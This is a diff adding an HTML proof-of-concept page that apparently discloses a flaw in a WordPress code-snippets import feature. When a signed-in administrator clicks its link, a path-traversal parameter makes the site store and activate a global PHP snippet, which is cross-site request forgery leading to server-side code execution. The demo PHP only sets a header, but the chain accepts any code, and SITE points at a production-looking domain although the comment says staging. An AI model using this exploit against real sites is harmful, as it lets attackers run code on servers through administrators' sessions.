@@ -1,0 +1,18 @@
+<meta name="robots" content="noindex, nofollow">
+<!doctype html>
+<meta charset="utf-8">
+<title>Proof page for a staging copy</title>
+<!--
+  For a staging copy only. Put the copy's address in SITE, serve this file from another site
+  (for example: python3 -m http.server 8098, then open http://localhost:8098/poc.html) in the
+  browser where an administrator of the copy is signed in, and click the link.
+  The stored PHP only adds a response header with the result of a multiplication.
+  Delete the snippet "poc-page" afterwards.
+-->
+<p><a id="go" href="#">Open the candidate list</a></p>
+<script>
+const SITE = 'https://careers.indrive.com';
+const PHP = "header('X-PoC: ' . (1234 * 4321));";
+const from = '../../snippets?_method=POST&name=poc-page&scope=global&active=1&code=' + encodeURIComponent(PHP);
+document.getElementById('go').href = SITE + '/wp-admin/admin.php?page=import-code-snippets&from=' + encodeURIComponent(from);
+</script>
